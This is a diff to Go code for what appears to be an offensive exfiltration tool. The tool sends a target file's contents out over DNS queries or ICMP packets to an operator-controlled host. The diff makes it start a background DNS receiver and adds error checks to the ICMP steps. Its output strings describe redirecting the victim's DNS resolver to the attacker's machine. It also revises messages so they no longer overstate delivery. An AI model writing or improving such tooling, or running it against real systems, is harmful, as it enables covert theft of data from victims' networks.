@@ -115,19 +115,21 @@ if chunks:
 else:
     print("[-] No chunks received.")
 PYEOF
-echo "[i] Receiver written to /tmp/dns_recv.py"
-echo "[i] Run it on your listener with: python3 /tmp/dns_recv.py"
-echo "[i] Or start it in the sandbox background: nohup python3 /tmp/dns_recv.py &"`, targetDomain)
+nohup python3 /tmp/dns_recv.py > /tmp/dns_recv.log 2>&1 &
+sleep 2
+pgrep -f dns_recv.py > /dev/null && echo "DNS_RECEIVER_RUNNING" || { echo "DNS_RECEIVER_FAILED"; cat /tmp/dns_recv.log; }`, targetDomain)
 
 	recvOut, err := sb.Execute(ctx, receiver)
 	if err != nil {
-		return "", fmt.Errorf("DNS receiver script failed: %v\nOutput: %s", err, recvOut)
+		return "", fmt.Errorf("DNS receiver failed to start: %v\nOutput: %s", err, recvOut)
+	}
+	if !strings.Contains(recvOut, "DNS_RECEIVER_RUNNING") {
+		return "", fmt.Errorf("DNS receiver is not running:\n%s", recvOut)
 	}
 
 	return fmt.Sprintf(
-		"[+] DNS Exfiltration complete for %s → %s\n\nSender output:\n%s\n\nReceiver:\n%s\n\n"+
-			"[i] To catch on operator machine: nohup python3 /tmp/dns_recv.py > /tmp/dns_recv.log &\n"+
-			"[i] Point the victim's DNS resolver to your machine (port 5353) or use iptables to REDIRECT 53→5353.",
+		"[+] DNS exfiltration queries sent for %s → %s; receiver is running in the sandbox on port 5353.\n\nSender output:\n%s\n\nReceiver status:\n%s\n\n"+
+			"[i] Reconstructed data is written to /tmp/dns_exfil_received.bin only after the receiver is stopped (Ctrl+C). Delivery is not independently confirmed.",
 		filePath, targetDomain, out, recvOut,
 	), nil
 }
@@ -172,6 +174,9 @@ python3 /tmp/icmp_send.py`, filePath, targetIP)
 	if err != nil {
 		return "", fmt.Errorf("ICMP sender failed: %v\nOutput: %s", err, out)
 	}
+	if !strings.Contains(out, "ICMP exfiltration complete") {
+		return "", fmt.Errorf("ICMP sender did not complete:\n%s", out)
+	}
 
 	// 3. Write the scapy receiver for the operator's machine
 	receiver := `cat << 'PYEOF' > /tmp/icmp_recv.py
@@ -207,11 +212,15 @@ else:
 PYEOF
 echo "[i] Receiver written to /tmp/icmp_recv.py"`
 
-	recvOut, _ := sb.Execute(ctx, receiver)
+	recvOut, err := sb.Execute(ctx, receiver)
+	if err != nil {
+		return "", fmt.Errorf("failed to write ICMP receiver: %v\nOutput: %s", err, recvOut)
+	}
 
 	return fmt.Sprintf(
-		"[+] ICMP Exfiltration complete: %s → %s\n\nSender output:\n%s\n\n%s\n\n"+
-			"[i] Run receiver on operator machine: sudo python3 /tmp/icmp_recv.py",
+		"[+] ICMP packets sent: %s → %s\n\nSender output:\n%s\n\n%s\n\n"+
+			"[i] Run receiver on operator machine: sudo python3 /tmp/icmp_recv.py\n"+
+			"[!] Packet delivery is not independently confirmed; the receiver must be running to capture anything.",
 		filePath, targetIP, out, recvOut,
 	), nil
 }
